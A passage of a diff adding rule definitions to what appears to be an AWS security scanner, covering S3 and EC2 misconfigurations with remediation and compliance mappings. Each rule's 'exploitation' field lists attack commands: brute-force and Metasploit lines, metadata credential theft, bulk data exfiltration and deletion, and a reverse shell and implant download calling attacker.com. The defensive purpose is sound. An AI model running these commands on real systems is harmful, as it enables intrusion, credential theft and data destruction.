+    remediation: "Enable default encryption: aws s3api put-bucket-encryption --bucket BUCKET --server-side-encryption-configuration '{\"Rules\":[{\"ApplyServerSideEncryptionByDefault\":{\"SSEAlgorithm\":\"aws:kms\"}}]}'. Use KMS CMKs for sensitive buckets."
+    exploitation: "aws s3api get-bucket-encryption --bucket BUCKET. Unencrypted buckets are easier to exfiltrate as there is no KMS key dependency. If bucket is accessible: aws s3 sync s3://BUCKET /tmp/data. No KMS decrypt permissions needed."
+    compliance:
+      - "CIS-AWS-2.1.2"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+      - "NIST-SC-28"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/bucket-encryption.html"
+
+  - id: CR-AWS-S3-006
+    title: "S3 bucket without access logging"
+    severity: medium
+    service: s3
+    resource_type: bucket
+    description: "S3 server access logging is not enabled for the bucket. Without logging, there is no record of who accessed the bucket, what objects were read or written, or when access occurred."
+    impact: "Without access logs, security teams cannot detect unauthorized data access, investigate data breaches, or meet audit requirements. Attackers can exfiltrate data from unlogged buckets without leaving a trace in bucket-level logs."
+    remediation: "Enable server access logging: aws s3api put-bucket-logging --bucket BUCKET --bucket-logging-status '{\"LoggingEnabled\":{\"TargetBucket\":\"LOG-BUCKET\",\"TargetPrefix\":\"s3-access-logs/BUCKET/\"}}'. Also enable CloudTrail S3 data events for comprehensive logging."
+    exploitation: "aws s3api get-bucket-logging --bucket BUCKET. No logging means data exfiltration leaves no bucket-level audit trail. If CloudTrail data events are also disabled, access is completely invisible. Exfiltrate at will: aws s3 sync s3://BUCKET /tmp/loot."
+    compliance:
+      - "CIS-AWS-2.1.3"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1530"
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/ServerLogs.html"
+
+  - id: CR-AWS-S3-007
+    title: "S3 bucket without versioning"
+    severity: medium
+    service: s3
+    resource_type: bucket
+    description: "S3 versioning is not enabled on the bucket. Without versioning, overwritten or deleted objects cannot be recovered, and there is no history of object changes."
+    impact: "Without versioning, data destruction is irreversible. Accidental deletions, ransomware attacks, or malicious insiders can permanently destroy data. Versioning also supports MFA Delete and cross-region replication."
+    remediation: "Enable versioning: aws s3api put-bucket-versioning --bucket BUCKET --versioning-configuration Status=Enabled. Implement lifecycle policies to manage version storage costs. Enable MFA Delete for critical buckets."
+    exploitation: "aws s3api get-bucket-versioning --bucket BUCKET. If no versioning and write access: aws s3 rm s3://BUCKET --recursive (permanent deletion). Overwrite objects with malicious versions: aws s3 cp backdoor.js s3://BUCKET/assets/app.js. No recovery possible."
+    compliance:
+      - "CIS-AWS-2.1.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/Versioning.html"
+
+  - id: CR-AWS-S3-008
+    title: "S3 Block Public Access not enabled"
+    severity: high
+    service: s3
+    resource_type: bucket
+    description: "S3 Block Public Access settings are not fully enabled at the bucket or account level. These settings provide a safety net that prevents any public access regardless of individual bucket policies or ACLs."
+    impact: "Without Block Public Access, misconfigured bucket policies or ACLs can expose data publicly. This is the most common root cause of S3 data breaches. Even if current settings are correct, future changes could introduce public access."
+    remediation: "Enable Block Public Access at account level: aws s3control put-public-access-block --account-id ACCT --public-access-block-configuration BlockPublicAcls=true,IgnorePublicAcls=true,BlockPublicPolicy=true,RestrictPublicBuckets=true. Also enable per-bucket."
+    exploitation: "aws s3api get-public-access-block --bucket BUCKET. Without BPA, check for public ACLs and policies: aws s3api get-bucket-acl, aws s3api get-bucket-policy. Any future policy change could expose data. BPA disabled = one misconfiguration away from breach."
+    compliance:
+      - "CIS-AWS-2.1.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/access-control-block-public-access.html"
+
+  - id: CR-AWS-S3-009
+    title: "S3 bucket with overly permissive CORS configuration"
+    severity: medium
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket has a CORS configuration that allows requests from any origin (AllowedOrigins: *) or allows all HTTP methods and headers. This can enable cross-origin data theft."
+    impact: "Permissive CORS allows malicious websites to make authenticated requests to the S3 bucket from a user's browser. If the bucket uses pre-signed URLs or cookies, an attacker's site could steal data from authorized users via their browser session."
+    remediation: "Restrict CORS to specific origins: aws s3api put-bucket-cors --bucket BUCKET --cors-configuration with specific AllowedOrigins, AllowedMethods, and AllowedHeaders. Remove wildcard origins."
+    exploitation: "aws s3api get-bucket-cors --bucket BUCKET. If AllowedOrigins: *, craft a malicious page that makes fetch requests to the S3 bucket. If authentication tokens are sent cross-origin, steal data via the victim's browser. XSS + permissive CORS = data theft."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5.9"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1530"
+      - "T1557"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/cors.html"
+
+  - id: CR-AWS-S3-010
+    title: "S3 bucket without MFA Delete"
+    severity: low
+    service: s3
+    resource_type: bucket
+    description: "S3 MFA Delete is not enabled on the bucket. MFA Delete requires multi-factor authentication to change versioning state or permanently delete object versions, providing protection against unauthorized deletion."
+    impact: "Without MFA Delete, an attacker with DeleteObject permissions can permanently delete all object versions. This removes the versioning safety net and enables irreversible data destruction."
+    remediation: "Enable MFA Delete (requires root account): aws s3api put-bucket-versioning --bucket BUCKET --versioning-configuration Status=Enabled,MFADelete=Enabled --mfa 'arn:aws:iam::ACCT:mfa/root-account-mfa-device TOKENCODE'."
+    exploitation: "aws s3api get-bucket-versioning --bucket BUCKET. Without MFA Delete and with write access: aws s3api delete-objects to permanently remove versions. aws s3api put-bucket-versioning --versioning-configuration Status=Suspended to disable versioning entirely."
+    compliance:
+      - "CIS-AWS-2.1.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/MultiFactorAuthenticationDelete.html"
+
+  - id: CR-AWS-S3-011
+    title: "S3 bucket without lifecycle policy"
+    severity: info
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket does not have a lifecycle policy configured. Lifecycle policies automate transitioning objects to cheaper storage classes and expiring old objects."
+    impact: "Without lifecycle policies, data accumulates indefinitely, increasing storage costs and the volume of potentially sensitive data at risk. Old data that should be deleted per retention policies remains accessible."
+    remediation: "Create a lifecycle policy: aws s3api put-bucket-lifecycle-configuration --bucket BUCKET --lifecycle-configuration with rules for transitioning to Glacier and expiring objects based on data retention requirements."
+    exploitation: "aws s3api get-bucket-lifecycle-configuration --bucket BUCKET. Without lifecycle policies, historical data accumulates. Old objects may contain credentials, PII, or sensitive data that should have been purged. Larger data sets = higher breach impact."
+    compliance:
+      - "SOC2-CC6.5"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/object-lifecycle-mgmt.html"
+
+  - id: CR-AWS-S3-012
+    title: "S3 bucket not using KMS encryption"
+    severity: medium
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket uses SSE-S3 (AES-256) instead of SSE-KMS for server-side encryption. KMS provides superior key management with audit logging, key rotation, and fine-grained access control via key policies."
+    impact: "SSE-S3 encryption keys are managed entirely by AWS with no customer visibility or control. KMS provides CloudTrail logging of key usage, automatic key rotation, and the ability to revoke access by modifying key policies."
+    remediation: "Switch to KMS encryption: aws s3api put-bucket-encryption --bucket BUCKET --server-side-encryption-configuration '{\"Rules\":[{\"ApplyServerSideEncryptionByDefault\":{\"SSEAlgorithm\":\"aws:kms\",\"KMSMasterKeyID\":\"KEY-ARN\"}}]}'. Use customer-managed CMKs for sensitive data."
+    exploitation: "aws s3api get-bucket-encryption --bucket BUCKET. SSE-S3 encryption cannot be independently audited. With SSE-KMS, decryption requires kms:Decrypt on the specific key - an additional access control layer. Without KMS, s3:GetObject alone suffices."
+    compliance:
+      - "CIS-AWS-2.1.2"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/UsingKMSEncryption.html"
+
+  - id: CR-AWS-S3-013
+    title: "S3 bucket replication not configured"
+    severity: low
+    service: s3
+    resource_type: bucket
+    description: "Cross-region replication is not configured for the S3 bucket. For buckets containing critical or compliance-sensitive data, replication provides geographic redundancy and disaster recovery."
+    impact: "Without replication, data exists in a single region. Regional outages, accidental deletion, or ransomware attacks could result in permanent data loss if backups are also in the same region."
+    remediation: "Configure cross-region replication: aws s3api put-bucket-replication --bucket BUCKET --replication-configuration with appropriate rules. Ensure the destination bucket is in a different region with its own encryption and access controls."
+    exploitation: "aws s3api get-bucket-replication --bucket BUCKET. Non-replicated buckets are single points of failure. Destroying data in one region is sufficient for complete data loss. Attackers targeting data destruction need only compromise one region."
+    compliance:
+      - "SOC2-CC7.5"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/replication.html"
+
+  - id: CR-AWS-S3-014
+    title: "S3 bucket allows HTTP access (not HTTPS only)"
+    severity: high
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket policy does not enforce HTTPS-only access via the aws:SecureTransport condition. Data transferred over HTTP is transmitted in plaintext and can be intercepted."
+    impact: "Without HTTPS enforcement, data transmitted to/from S3 can be intercepted via man-in-the-middle attacks. Access keys used in HTTP requests are exposed in plaintext. This violates encryption-in-transit requirements."
+    remediation: "Add a bucket policy denying non-HTTPS requests: {\"Effect\":\"Deny\",\"Principal\":\"*\",\"Action\":\"s3:*\",\"Resource\":[\"arn:aws:s3:::BUCKET\",\"arn:aws:s3:::BUCKET/*\"],\"Condition\":{\"Bool\":{\"aws:SecureTransport\":\"false\"}}}."
+    exploitation: "aws s3api get-bucket-policy --bucket BUCKET. If HTTP allowed: MitM attacks on the network path can intercept data and credentials. On shared networks, ARP spoofing + packet capture to steal S3 data in transit. AWS access keys in HTTP headers are plaintext."
+    compliance:
+      - "CIS-AWS-2.1.5"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-4.1"
+      - "NIST-SC-8"
+    mitre_attack:
+      - "T1557"
+      - "T1040"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/security-best-practices.html"
+      - "https://repost.aws/knowledge-center/s3-bucket-policy-for-config-rule"
+
+  - id: CR-AWS-S3-015
+    title: "S3 Object Lock not enabled"
+    severity: low
+    service: s3
+    resource_type: bucket
+    description: "S3 Object Lock is not enabled on the bucket. Object Lock provides WORM (Write Once Read Many) protection that prevents object deletion or modification for a specified retention period."
+    impact: "Without Object Lock, objects can be deleted or overwritten by any principal with appropriate permissions. For compliance-critical data (financial records, audit logs), Object Lock provides regulatory-grade immutability."
+    remediation: "Enable Object Lock when creating the bucket (cannot be added to existing buckets): aws s3api create-bucket --bucket BUCKET --object-lock-enabled-for-bucket. Set a default retention policy with governance or compliance mode."
+    exploitation: "aws s3api get-object-lock-configuration --bucket BUCKET. Without Object Lock, data can be permanently destroyed with write permissions. Ransomware can overwrite all objects. Object Lock in compliance mode prevents even root from deleting."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+      - "SEC-17a-4"
+    mitre_attack:
+      - "T1485"
+      - "T1486"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/object-lock.html"
+
+  - id: CR-AWS-S3-016
+    title: "S3 bucket with overly broad bucket policy"
+    severity: high
+    service: s3
+    resource_type: bucket
+    description: "An S3 bucket policy grants broad permissions (s3:*, s3:Get*, s3:Put*) to principals beyond what is necessary. Even with specific principal ARNs, overly broad action grants violate least privilege."
+    impact: "Broad action grants provide more access than intended. s3:* includes administrative actions like PutBucketPolicy, DeleteBucket, and PutLifecycleConfiguration. An attacker who compromises a principal with broad S3 permissions can modify bucket security settings."
+    remediation: "Scope bucket policy actions to the minimum required (e.g., s3:GetObject instead of s3:*). Separate read and write policies. Use IAM Access Analyzer to identify and reduce overly broad permissions. Add conditions to restrict by VPC, IP, or organization."
+    exploitation: "aws s3api get-bucket-policy --bucket BUCKET. If policy grants s3:* to a compromisable principal: aws s3api put-bucket-policy to add public access. aws s3api put-bucket-acl --acl public-read. Modify bucket for persistent access or data exfiltration."
+    compliance:
+      - "CIS-AWS-2.1.1"
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-6"
+    mitre_attack:
+      - "T1530"
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/AmazonS3/latest/userguide/bucket-policies.html"
+
+  # ============================================================================
+  # EC2 Rules (16)
+  # ============================================================================
+
+  - id: CR-AWS-EC2-001
+    title: "Security group allows SSH from 0.0.0.0/0"
+    severity: critical
+    service: ec2
+    resource_type: security_group
+    description: "A security group allows inbound SSH (TCP port 22) traffic from any IP address (0.0.0.0/0 or ::/0). This exposes SSH to the entire internet, making instances vulnerable to brute-force attacks and exploitation of SSH vulnerabilities."
+    impact: "Internet-exposed SSH is the number one attack vector for cloud instance compromise. Automated bots continuously scan for open SSH ports and attempt brute-force attacks, default credential exploitation, and SSH vulnerability exploitation."
+    remediation: "Restrict SSH access to specific IP ranges or CIDR blocks. Use AWS Systems Manager Session Manager for shell access without opening any inbound ports. Implement AWS VPN or Direct Connect for administrative access. If SSH is required, use a bastion host pattern."
+    exploitation: "nmap -sV -p22 TARGET_IP. hydra -l ec2-user -P wordlist.txt ssh://TARGET_IP. If key-based: check for exposed SSH keys in repos, S3 buckets, or instance metadata. Metasploit: use auxiliary/scanner/ssh/ssh_login. Post-access: pivot to internal network, query IMDS for IAM credentials."
+    compliance:
+      - "CIS-AWS-5.2"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-17"
+    mitre_attack:
+      - "T1021.004"
+      - "T1110"
+      - "T1133"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+      - "https://docs.aws.amazon.com/systems-manager/latest/userguide/session-manager.html"
+
+  - id: CR-AWS-EC2-002
+    title: "Security group allows RDP from 0.0.0.0/0"
+    severity: critical
+    service: ec2
+    resource_type: security_group
+    description: "A security group allows inbound RDP (TCP port 3389) traffic from any IP address (0.0.0.0/0 or ::/0). This exposes RDP to the entire internet, a common vector for ransomware and unauthorized access."
+    impact: "Internet-exposed RDP is a primary ransomware delivery vector. BlueKeep (CVE-2019-0708) and similar RDP vulnerabilities enable remote code execution. Brute-force attacks against RDP are automated and continuous."
+    remediation: "Remove 0.0.0.0/0 from RDP security group rules. Use AWS Systems Manager Fleet Manager for remote desktop access. Implement VPN or Direct Connect for administrative access. If RDP is required, restrict to specific IPs and enable NLA."
+    exploitation: "nmap -sV -p3389 TARGET_IP. crowbar -b rdp -s TARGET_IP/32 -U users.txt -C pass.txt. Check for BlueKeep: use auxiliary/scanner/rdp/cve_2019_0708_bluekeep (Metasploit). xfreerdp /v:TARGET_IP /u:Administrator /p:password for access."
+    compliance:
+      - "CIS-AWS-5.3"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-17"
+    mitre_attack:
+      - "T1021"
+      - "T1110"
+      - "T1133"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+
+  - id: CR-AWS-EC2-003
+    title: "Security group allows all traffic from 0.0.0.0/0"
+    severity: critical
+    service: ec2
+    resource_type: security_group
+    description: "A security group allows all inbound traffic (all ports, all protocols) from any IP address (0.0.0.0/0). This effectively disables network-level access control."
+    impact: "All services running on associated instances are exposed to the internet. Any vulnerability in any service is immediately exploitable. This includes databases, admin panels, debugging interfaces, and internal services that should never be internet-facing."
+    remediation: "Remove the allow-all rule immediately. Create specific rules for each required service with the minimum necessary source CIDR. Use separate security groups for different tiers (web, app, database). Implement NACLs as an additional layer."
+    exploitation: "nmap -sS -p- TARGET_IP (full port scan). All services are reachable - check for databases (3306, 5432, 27017), admin panels (8080, 8443), Redis (6379), Elasticsearch (9200), memcached (11211). Each open service is an attack vector."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1190"
+      - "T1046"
+      - "T1133"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+
+  - id: CR-AWS-EC2-004
+    title: "EC2 instance using IMDSv1"
+    severity: high
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance is configured to allow Instance Metadata Service version 1 (IMDSv1). IMDSv1 is vulnerable to Server-Side Request Forgery (SSRF) attacks that can steal IAM role credentials from the metadata endpoint."
+    impact: "SSRF vulnerabilities in applications running on the instance can be exploited to retrieve IAM role credentials from http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE. This is one of the most common cloud exploitation techniques."
+    remediation: "Enforce IMDSv2: aws ec2 modify-instance-metadata-options --instance-id INSTANCE --http-tokens required --http-endpoint enabled. IMDSv2 requires a session token obtained via PUT request, mitigating SSRF attacks."
+    exploitation: "SSRF via vulnerable web app: curl http://169.254.169.254/latest/meta-data/iam/security-credentials/ (get role name). curl http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME (get credentials). Use stolen AccessKeyId, SecretAccessKey, Token. Capital One breach used this exact technique."
+    compliance:
+      - "CIS-AWS-5.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5.9"
+    mitre_attack:
+      - "T1552.005"
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/configuring-instance-metadata-service.html"
+      - "https://aws.amazon.com/blogs/security/defense-in-depth-open-firewalls-reverse-proxies-ssrf-vulnerabilities-ec2-instance-metadata-service/"
+
+  - id: CR-AWS-EC2-005
+    title: "EC2 instance with public IP address"
+    severity: medium
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance has a public IP address assigned, making it directly reachable from the internet. Instances should use private IPs and be accessed through load balancers, NAT gateways, or VPN connections."
+    impact: "Public IPs increase the attack surface by making instances directly addressable from the internet. Combined with permissive security groups, public IPs expose services that should be internal-only. Public IPs also enable direct C2 communication if compromised."
+    remediation: "Remove unnecessary public IPs. Use NAT gateways for outbound internet access from private subnets. Place instances behind ALB/NLB for inbound traffic. Use VPN or Direct Connect for administrative access. Disable auto-assign public IP on subnets."
+    exploitation: "aws ec2 describe-instances --query 'Reservations[].Instances[?PublicIpAddress!=null].[InstanceId,PublicIpAddress]'. Scan public IPs: nmap -sS -p- IP. Public instances are directly reachable for exploitation. After compromise, public IP enables easy C2."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1133"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/using-instance-addressing.html"
+
+  - id: CR-AWS-EC2-006
+    title: "EBS volume not encrypted"
+    severity: high
+    service: ec2
+    resource_type: volume
+    description: "An EBS volume is not encrypted. Unencrypted EBS volumes store data in plaintext, and their snapshots are also unencrypted. EBS encryption uses AWS KMS keys and encrypts data at rest, in transit between the instance and volume, and all snapshots."
+    impact: "Unencrypted volumes expose data if the underlying storage hardware is compromised or if snapshots are shared. EBS snapshots of unencrypted volumes can be copied to other accounts, enabling data theft."
+    remediation: "Enable EBS encryption by default: aws ec2 enable-ebs-encryption-by-default. For existing volumes, create an encrypted snapshot and restore. Use customer-managed KMS keys for sensitive workloads."
+    exploitation: "aws ec2 describe-volumes --filters Name=encrypted,Values=false. If attacker has snapshot access: aws ec2 create-snapshot --volume-id VOL, aws ec2 copy-snapshot to attacker account, attach and mount to read all data. No KMS key dependency for unencrypted volumes."
+    compliance:
+      - "CIS-AWS-2.2.1"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+      - "NIST-SC-28"
+    mitre_attack:
+      - "T1530"
+      - "T1537"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/EBSEncryption.html"
+
+  - id: CR-AWS-EC2-007
+    title: "EC2 instance not using IAM role"
+    severity: medium
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance does not have an IAM instance profile (role) attached. Applications on the instance may be using long-lived access keys instead of temporary role credentials for AWS API access."
+    impact: "Without an IAM role, applications typically use hardcoded or file-based access keys. These long-lived credentials are more likely to be exposed through code, logs, or configuration files. IAM roles provide automatic credential rotation."
+    remediation: "Create an IAM role with the minimum required permissions and attach it as an instance profile: aws ec2 associate-iam-instance-profile --instance-id INSTANCE --iam-instance-profile Name=PROFILE. Remove any hardcoded access keys from the instance."
+    exploitation: "aws ec2 describe-instances --query 'Reservations[].Instances[?IamInstanceProfile==null].InstanceId'. Instances without roles likely have access keys stored locally. If compromised: cat ~/.aws/credentials, search for AKIA in env vars, config files, and application code."
+    compliance:
+      - "CIS-AWS-1.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2"
+    mitre_attack:
+      - "T1552"
+      - "T1078.004"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/iam-roles-for-amazon-ec2.html"
+
+  - id: CR-AWS-EC2-008
+    title: "Security group with unrestricted egress"
+    severity: low
+    service: ec2
+    resource_type: security_group
+    description: "A security group allows all outbound traffic to any destination (0.0.0.0/0 on all ports). While this is the AWS default, unrestricted egress enables data exfiltration and C2 communication from compromised instances."
+    impact: "Unrestricted egress allows compromised instances to communicate with attacker-controlled infrastructure, exfiltrate data to any internet destination, download additional malware, and participate in botnets or cryptomining."
+    remediation: "Restrict outbound traffic to only required destinations and ports. Allow HTTPS (443) to specific endpoints, DNS (53) to VPC DNS. Use VPC endpoints for AWS service access. Implement egress filtering with AWS Network Firewall."
+    exploitation: "After compromise, unrestricted egress enables: reverse shell (nc -e /bin/bash attacker.com 4444), data exfiltration (aws s3 sync /sensitive s3://attacker-bucket), download tools (curl attacker.com/implant), DNS tunneling (iodine)."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3.4"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1537"
+      - "T1041"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+
+  - id: CR-AWS-EC2-009
+    title: "Public AMI detected"
+    severity: high
+    service: ec2
+    resource_type: ami
+    description: "An AMI (Amazon Machine Image) owned by the account is shared publicly. Public AMIs are accessible to all AWS users and may contain sensitive data, credentials, or proprietary software."
+    impact: "Public AMIs may expose embedded credentials, SSH keys, application code, database connection strings, and internal network configurations. Attackers regularly scan public AMIs for sensitive data and credentials."
+    remediation: "Make the AMI private: aws ec2 modify-image-attribute --image-id AMI --launch-permission '{\"Remove\":[{\"Group\":\"all\"}]}'. Review all public AMIs and either make them private or ensure they contain no sensitive data."
+    exploitation: "aws ec2 describe-images --owners ACCOUNT_ID --filters Name=is-public,Values=true. Launch the public AMI: aws ec2 run-instances --image-id AMI. Mount the volume and search for credentials: grep -r 'password\\|secret\\|key' /mnt/. Check ~/.ssh/, /etc/shadow, .env files."
+    compliance:
+      - "CIS-AWS-2.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1580"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/sharing-amis.html"
+
+  - id: CR-AWS-EC2-010
+    title: "EC2 instance with user data containing secrets"
+    severity: critical
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance's user data script contains hardcoded secrets such as passwords, API keys, database credentials, or tokens. User data is accessible to anyone with ec2:DescribeInstanceAttribute permissions."
+    impact: "User data is not encrypted and can be retrieved by any IAM principal with describe permissions. It is also accessible from the instance metadata endpoint. Secrets in user data can be harvested by attackers for lateral movement and privilege escalation."
+    remediation: "Remove secrets from user data. Use AWS Secrets Manager, SSM Parameter Store (SecureString), or IAM roles for credential distribution. Retrieve secrets at boot time using instance role permissions. Rotate any secrets that were previously in user data."
+    exploitation: "aws ec2 describe-instance-attribute --instance-id INSTANCE --attribute userData | jq -r '.UserData.Value' | base64 -d. From the instance: curl http://169.254.169.254/latest/user-data. Search for passwords, API keys, connection strings. Use discovered credentials for lateral movement."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5.3"
+      - "NIST-IA-5(7)"
+    mitre_attack:
+      - "T1552"
+      - "T1552.005"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instancedata-add-user-data.html"
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-instance-metadata.html"
+
+  - id: CR-AWS-EC2-011
+    title: "Security group allows database ports from 0.0.0.0/0"
+    severity: critical
+    service: ec2
+    resource_type: security_group
+    description: "A security group allows inbound traffic on common database ports (3306 MySQL, 5432 PostgreSQL, 1433 MSSQL, 27017 MongoDB, 6379 Redis, 9200 Elasticsearch) from any IP address (0.0.0.0/0)."
+    impact: "Internet-exposed databases are prime targets for data theft, ransomware, and cryptomining. Many databases have default credentials or known vulnerabilities. Exposed Redis and MongoDB instances are routinely compromised by automated attacks."
+    remediation: "Remove 0.0.0.0/0 from database port security group rules. Databases should only be accessible from application subnets. Use VPC security groups to restrict access to specific security group IDs. Consider using RDS with private subnets."
+    exploitation: "nmap -sV -p3306,5432,1433,27017,6379,9200 TARGET_IP. mysql -h TARGET_IP -u root (default creds). redis-cli -h TARGET_IP (unauthenticated Redis). mongo mongodb://TARGET_IP:27017 (unauthenticated MongoDB). Metasploit: use exploit/multi/misc/mysql_exploit."
+    compliance:
+      - "CIS-AWS-5.2"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1190"
+      - "T1046"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+
+  - id: CR-AWS-EC2-012
+    title: "EC2 instance without detailed monitoring"
+    severity: low
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance has only basic monitoring (5-minute intervals) enabled instead of detailed monitoring (1-minute intervals). Detailed monitoring provides faster detection of performance issues and security incidents."
+    impact: "Basic 5-minute monitoring may miss short-duration events including CPU spikes from cryptomining, brief network exfiltration bursts, or rapid auto-scaling events. Slower detection means slower incident response."
+    remediation: "Enable detailed monitoring: aws ec2 monitor-instances --instance-ids INSTANCE. Enable for Auto Scaling groups. Configure CloudWatch alarms on key metrics with appropriate thresholds."
+    exploitation: "Less granular monitoring gives attackers more time to operate. Brief data exfiltration or cryptomining bursts between 5-minute samples may go undetected. Coordinate attacks to fall between monitoring intervals."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/using-cloudwatch-new.html"
+
+  - id: CR-AWS-EC2-013
+    title: "Security group with no description"
+    severity: info
+    service: ec2
+    resource_type: security_group
+    description: "A security group has no description or uses a generic default description. Descriptions help administrators understand the purpose of security groups and identify misconfigured or orphaned groups."
+    impact: "Undocumented security groups complicate security audits and incident response. Teams may be unable to determine if a security group is still needed, leading to stale rules that increase the attack surface."
+    remediation: "Add meaningful descriptions to all security groups: aws ec2 create-security-group --description 'Web tier - allows HTTPS from ALB'. Document the intended purpose, owning team, and associated workload."
+    exploitation: "Undescribed security groups are more likely to be abandoned and misconfigured. During enumeration: aws ec2 describe-security-groups --query 'SecurityGroups[?Description==``]' to find potentially neglected groups with overly permissive rules."
+    compliance:
+      - "SOC2-CC6.3"
+      - "NIST-CM-2"
+    mitre_attack:
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ec2-security-groups.html"
+
+  - id: CR-AWS-EC2-014
+    title: "Default security group allows traffic"
+    severity: medium
+    service: ec2
+    resource_type: security_group
+    description: "The default security group for a VPC has been modified to allow inbound or outbound traffic. The CIS benchmark requires that the default security group restricts all traffic, as it is automatically assigned to resources when no other group is specified."
+    impact: "Resources launched without explicitly specifying a security group inherit the default group. If the default group allows traffic, these resources are unintentionally exposed. This creates a safety gap for resources deployed by automation or less experienced users."
+    remediation: "Remove all inbound and outbound rules from the default security group: aws ec2 revoke-security-group-ingress/egress. Never use the default security group for any workload. Create purpose-specific security groups instead."
+    exploitation: "aws ec2 describe-security-groups --group-names default. If default SG allows inbound traffic, any resource accidentally using it is exposed. Launch instances without specifying SG to inherit permissive default. Common in automated deployments."
+    compliance:
+      - "CIS-AWS-5.4"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/default-security-group.html"
+
+  - id: CR-AWS-EC2-015
+    title: "EBS snapshot is public"
+    severity: critical
+    service: ec2
+    resource_type: snapshot
+    description: "An EBS snapshot is shared publicly, making it accessible to all AWS accounts. Public snapshots can be copied and analyzed by anyone, potentially exposing sensitive data, credentials, and system configurations."
+    impact: "Public EBS snapshots expose the complete contents of the volume at snapshot time. This includes operating system data, application code, database files, credentials, SSH keys, and all other stored data. Attackers actively scan for public snapshots."
